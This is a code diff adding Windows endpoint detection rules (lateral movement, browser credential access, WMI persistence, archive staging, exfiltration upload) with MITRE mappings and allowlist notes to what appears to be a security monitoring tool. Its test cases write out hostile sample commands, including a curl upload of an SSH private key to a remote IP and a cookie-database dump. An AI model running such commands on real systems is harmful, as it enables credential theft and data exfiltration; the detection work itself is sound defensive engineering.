+               mitre_technique="Remote Services: SMB/Windows Admin Shares",
+               mitre_technique_id="T1021.002", sub_technique="SMB/Windows Admin Shares", fn=rule_lateral_remote_execution,
+               conditions=("command_line invokes psexec/\\host, winrs -r:, wmic /node:, schtasks /s, sc \\\\host create, evil-winrm or wmiexec"),
+               false_positive_notes="Sanctioned remote administration from jump hosts should be allowlisted by exact tool hash and target host.",
+               test_cases=("positive: psexec.exe \\\\fs01 -s cmd.exe",
+                           "negative: mstsc.exe /v:fs01")),
+    StaticRule(rule_id="AEGIS-S029", version="1.0", confidence="medium",
+               name="Browser Credential Access", severity=SEV_MEDIUM,
+               description="Command line copies, queries or archives browser credential stores (Login Data, cookies, logins.json, key4.db).",
+               mitre_tactic_id="TA0006", mitre_tactic="Credential Access",
+               mitre_technique="Credentials from Password Stores: Credentials from Web Browsers",
+               mitre_technique_id="T1555.003", sub_technique="Credentials from Web Browsers", fn=rule_browser_credential_access,
+               conditions=("command_line names a browser credential file and an access/archive/upload tool"),
+               false_positive_notes="Browser profile backup tools must be allowlisted by exact path/hash and target profile path.",
+               test_cases=("positive: sqlite3.exe Cookies.sqlite 'select * from cookies'",
+                           "negative: chrome.exe --profile-directory=Default")),
+    StaticRule(rule_id="AEGIS-S030", version="1.0", confidence="high",
+               name="WMI Event Subscription Persistence", severity=SEV_HIGH,
+               description="WMI event subscription created for persistence (root\\\\subscription, CommandLineEventConsumer, Register-WmiEvent).",
+               mitre_tactic_id="TA0003", mitre_tactic="Persistence",
+               mitre_technique="Event Triggered Execution: Windows Management Instrumentation Event Subscription",
+               mitre_technique_id="T1546.003", sub_technique="WMI Event Subscription", fn=rule_wmi_event_subscription,
+               conditions=("command_line references root\\subscription, CommandLineEventConsumer, ActiveScriptEventConsumer, Register-WmiEvent or Set-WmiInstance"),
+               false_positive_notes="WMI monitoring agents using subscriptions need per-hash allowlist; WMI queries alone are excluded.",
+               test_cases=("positive: powershell Register-WmiEvent -Query 'select * from __InstanceCreationEvent'",
+                           "negative: wmic OS get Caption")),
+    StaticRule(rule_id="AEGIS-S031", version="1.0", confidence="medium",
+               name="Sensitive Archive Staging", severity=SEV_MEDIUM,
+               description="Archive utility (7z/rar/zip/tar/makecab) targeting credential, browser, SSH, wallet or user document paths.",
+               mitre_tactic_id="TA0009", mitre_tactic="Collection",
+               mitre_technique="Archive Collected Data: Archive via Utility",
+               mitre_technique_id="T1560.001", sub_technique="Archive via Utility", fn=rule_archive_sensitive_staging,
+               conditions=("command_line invokes an archive utility and targets a sensitive path marker"),
+               false_positive_notes="Weekly backup scripts should be allowlisted by exact script path/hash and archive destination; project archives without sensitive markers do not trigger.",
+               test_cases=("positive: 7z a -p C:\\temp\\a.7z C:\\Users\\u\\Documents",
+                           "negative: 7z a project.zip C:\\work\\repo")),
+    StaticRule(rule_id="AEGIS-S032", version="1.0", confidence="medium",
+               name="Sensitive Exfiltration Upload", severity=SEV_HIGH,
+               description="Upload of sensitive files via curl/wget/rclone/cloud CLI to a remote destination.",
+               mitre_tactic_id="TA0010", mitre_tactic="Exfiltration",
+               mitre_technique="Exfiltration Over C2 Channel", mitre_technique_id="T1041",
+               sub_technique="HTTP(S)/cloud upload", fn=rule_http_sensitive_exfiltration,
+               conditions=("command_line invokes an upload tool to http(s)/ftp/s3/remote with a sensitive file marker"),
+               false_positive_notes="Developer uploads of source files are not sensitive; localhost/private destinations and project paths are excluded.",
+               test_cases=("positive: curl.exe --upload-file C:\\Users\\u\\.ssh\\id_rsa https://203.0.113.9/u",
+                           "negative: curl.exe --upload-file build.zip http://127.0.0.1:8080/u")),
 ]
 
 ALL_RULES = [s.fn for s in STATIC_RULES]
@@ -1552,6 +2007,66 @@ RULE_NOTES: dict[str, dict] = {
         "allowlist": ("Module names and hashes approved by the platform team for the host role",
                       "Hosts whose baseline is captured before the maintenance window"),
     },
+    "AEGIS-S023": {
+        "exceptions": ("Installer/CI scripts that pipe official remote installers to a shell",
+                       "Dev build commands without remote execution"),
+        "allowlist": ("Exact script path/hash for approved bootstrap scripts",
+                      "Pinned remote URL and signer validated by the platform team"),
+    },
+    "AEGIS-S024": {
+        "exceptions": ("Forensic/EDR collection of LSASS or SAM under a change ticket",
+                       "Backup software exporting registry hives in a maintenance window"),
+        "allowlist": ("Exact tool hash and host role for sanctioned memory capture",
+                      "Backup service account scoped to specific hosts"),
+    },
+    "AEGIS-S025": {
+        "exceptions": ("Package managers and signed installers registering their own service",
+                       "Management agents installed from a trusted path"),
+        "allowlist": ("Exact service name plus signed binary path/hash",
+                      "Hosts in a maintenance window with a change ticket"),
+    },
+    "AEGIS-S026": {
+        "exceptions": ("Documented renamed Windows test builds in lab images",
+                       "Compatibility layers whose author is verified"),
+        "allowlist": ("Exact process path and file hash for the renamed binary",
+                      "Lab hosts excluded by site policy"),
+    },
+    "AEGIS-S027": {
+        "exceptions": ("Accessibility or deployment scripts writing HKCU Classes from a signed tool",
+                       "Red-team simulations covered by a canary rule"),
+        "allowlist": ("Exact script path/hash and target registry key",
+                      "Signed enterprise deployment tool on approved hosts"),
+    },
+    "AEGIS-S028": {
+        "exceptions": ("Sanctioned jump-host administration via PsExec/WinRM",
+                       "Patch orchestration targeting managed servers"),
+        "allowlist": ("Exact tool hash, source host and target inventory",
+                      "Admin account scoped to the management VLAN"),
+    },
+    "AEGIS-S029": {
+        "exceptions": ("Approved browser profile backup/migration tool with signed binary",
+                       "DFIR collection of browser stores by an analyst"),
+        "allowlist": ("Exact backup tool path/hash and target profile path",
+                      "Hosts with a documented profile-migration policy"),
+    },
+    "AEGIS-S030": {
+        "exceptions": ("Monitoring agents using WMI temporary event consumers",
+                       "Inventory tools querying WMI without creating subscriptions"),
+        "allowlist": ("Exact monitoring agent hash and subscription namespace",
+                      "Read-only WMI queries excluded by rule conditions"),
+    },
+    "AEGIS-S031": {
+        "exceptions": ("Weekly backup scripts archiving user documents on a schedule",
+                       "Signed archiver creating projects outside sensitive paths"),
+        "allowlist": ("Exact backup script path/hash and archive destination",
+                      "Hosts declared as encrypted backup workstations"),
+    },
+    "AEGIS-S032": {
+        "exceptions": ("Sanctioned cloud backup upload from an approved tool",
+                       "Developer uploads that do not touch sensitive paths"),
+        "allowlist": ("Exact uploader path/hash and destination domain",
+                      "Private/loopback destinations excluded by rule conditions"),
+    },
     "custom": {
         "exceptions": ("No standard exceptions for custom rules"),
         "allowlist": ("No standard allowlist for custom rules"),
@@ -1577,18 +2092,40 @@ def rule_catalog() -> list[dict]:
     out = []
     for s in STATIC_RULES:
         notes = RULE_NOTES.get(s.rule_id, {})
+        exceptions = list(notes.get("exceptions", []))
+        allowlist = list(notes.get("allowlist", []))
+        sub_technique = s.sub_technique or s.mitre_technique
+        conditions = list(s.conditions) or [
+            f"process/event matches rule '{s.name}'", s.description,
+        ]
+        false_positive_notes = s.false_positive_notes or "; ".join(exceptions)
+        test_cases = list(s.test_cases) or [
+            f"positive: event matching {s.rule_id} ({s.name})",
+            f"negative: benign event without {s.rule_id} indicators",
+        ]
         out.append({
+            # Campi canonici del catalogo.
+            "id": s.rule_id,
             "rule_id": s.rule_id,
             "name": s.name,
             "version": s.version,
-            "confidence": s.confidence,
+            "tactic": s.mitre_tactic,
+            "tactic_id": s.mitre_tactic_id,
+            "technique": s.mitre_technique,
+            "technique_id": s.mitre_technique_id,
+            "sub_technique": sub_technique,
             "severity": s.severity,
+            "confidence": s.confidence,
+            "conditions": conditions,
+            "false_positive_notes": false_positive_notes,
+            "test_cases": test_cases,
+            # Alias retro-compatibili UI/API.
             "mitre_tactic_id": s.mitre_tactic_id,
             "mitre_tactic": s.mitre_tactic,
             "mitre_technique_id": s.mitre_technique_id,
             "mitre_technique": s.mitre_technique,
             "description": s.description,
-            "exceptions": list(notes.get("exceptions", [])),
-            "allowlist": list(notes.get("allowlist", [])),
+            "exceptions": exceptions,
+            "allowlist": allowlist,
         })
     return out
